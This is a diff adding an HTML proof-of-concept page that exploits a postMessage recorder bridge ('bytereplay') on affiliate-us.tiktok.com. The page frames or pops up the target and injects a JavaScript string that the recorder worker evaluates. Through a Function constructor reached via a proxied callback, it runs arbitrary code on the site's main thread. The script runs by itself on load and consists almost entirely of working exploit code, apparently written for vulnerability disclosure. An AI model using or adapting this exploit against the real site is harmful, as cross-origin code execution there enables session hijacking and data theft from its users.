@@ -1,0 +1,68 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>PoC: alert() on affiliate-us.tiktok.com from a page on another site (bytereplay bridge)</title></head>
+<body style="font:14px/1.45 system-ui;margin:16px">
+<button id="go" style="font:16px system-ui;padding:8px 14px">run</button>
+<pre id="show" style="background:#f4f4f4;padding:8px;white-space:pre-wrap"></pre>
+<script>
+(function(){
+  var T0=Date.now(), log=[];
+  var ORIGIN='https://affiliate-us.tiktok.com', PAGE=ORIGIN+'/errorpage';
+  var BEACON=ORIGIN+'/i76sink/';
+  var Q=location.search;
+  var MODE=(Q.match(/mode=(popup|iframe)/)||[])[1]||'iframe';
+  var AUTO=true;
+  // the text the recorder worker builds a function from ON THE PAGE (main thread)
+  var MAIN=(/noalert=1/.test(Q)?"":"alert(document.domain);")+"try{(window.opener||window.parent).postMessage({i76:'ran',domain:document.domain,href:location.href},'*')}catch(e){}";
+  function L(s){log.push(((Date.now()-T0)/1000).toFixed(2)+'s '+s);document.documentElement.setAttribute('data-i76',log.join('\n'));}
+  function post(w,type,payload){w.postMessage({topic:'bytereplay.bridging',message:payload===undefined?{type:type}:{type:type,payload:payload}},ORIGIN);}
+  function ir(){
+    // this string is eval'd inside the recorder worker of affiliate-us.tiktok.com
+    return "(function(){var B="+JSON.stringify(BEACON)+";"+
+    "function tell(s){try{fetch(B+encodeURIComponent(String(s)).slice(0,200),{mode:'no-cors'})}catch(e){}}"+
+    "try{var P=RecordingManagerImpl.prototype;"+
+    "if(!P.__i76){var orig=P.on;P.__i76=1;tell('eval-ran-in-worker');"+
+    "P.on=function(ev,fn){try{if(typeof fn==='function'&&!P.__i76done){P.__i76done=1;tell('got-main-thread-object:'+ev);"+
+    "var F=fn.constructor.constructor;"+ // Comlink path root.constructor.constructor = Function, resolved on the page
+    "new F("+JSON.stringify(MAIN)+").then(function(g){return g()}).then(function(){tell('main-thread-code-returned')},function(e){tell('chain-error:'+e)});}}catch(e){tell('hook-error:'+e)}"+
+    "return orig.call(this,ev,fn)};}}catch(e){tell('eval-error:'+e)}"+
+    "return function(p,h){return {path:p,headers:h}};})()";
+  }
+  var st={hs:0,polls:0,w:null};
+  function start(w){
+    L('send InitRecorder (options.interceptRequest is a JS string)');
+    post(w,'InitRecorder',{options:{interceptRequest:ir()}});
+    setTimeout(function(){L('send StartRecording');post(w,'StartRecording',{parent:'i76',refType:'iframe',meta:{}});},300);
+  }
+  window.addEventListener('message',function(e){
+    var d=e.data;
+    if(d&&d.i76){L('REPORT FROM PAGE MAIN THREAD: '+JSON.stringify(d)+' origin='+e.origin);return;}
+    var m=(d&&d.topic==='bytereplay.bridging')?d.message:null;
+    if(!m) return;
+    if(MODE==='popup'&&e.source!==st.w) return;
+    if(MODE==='iframe'&&(!st.f||e.source!==st.f.contentWindow)) return;
+    L('recv origin='+e.origin+' '+JSON.stringify(m).slice(0,160));
+    // (2500 ms: if a window named i76 already exists its old document answers the handshake while the new one loads)
+    if(m.type==='internal.connected'&&!st.hs&&Date.now()-(st.t0||0)>2500){st.hs=1;clearInterval(st.timer);L('bridge accepted this origin: '+location.origin);start(e.source);}
+    if(m.type==='internal.handshake'&&MODE==='iframe'&&!st.hs){st.hs=1;L('framed page handshakes with its parent (this page)');post(e.source,'internal.connected');start(e.source);}
+  });
+  function run(){
+    L('mode '+MODE+'; this page origin '+location.origin);
+    if(MODE==='popup'){
+      st.w=window.open(PAGE,'i76');
+      if(!st.w){L('popup blocked');return;}
+      L('popup opened: '+PAGE);
+      st.timer=setInterval(function(){if(st.hs){clearInterval(st.timer);return;}post(st.w,'internal.handshake');st.polls++;},300);
+    }else{
+      st.f=document.createElement('iframe');st.f.style='width:860px;height:420px;border:1px solid #999';
+      st.f.src=PAGE;document.body.appendChild(st.f);L('iframe added: '+PAGE);
+    }
+  }
+  document.getElementById('go').addEventListener('click',run);
+  L('harness ready');
+  if(AUTO) run();
+})();
+</script>
+<script>
+setInterval(function(){document.getElementById('show').textContent=document.documentElement.getAttribute('data-i76')||'';},300);
+</script>
+</body></html>
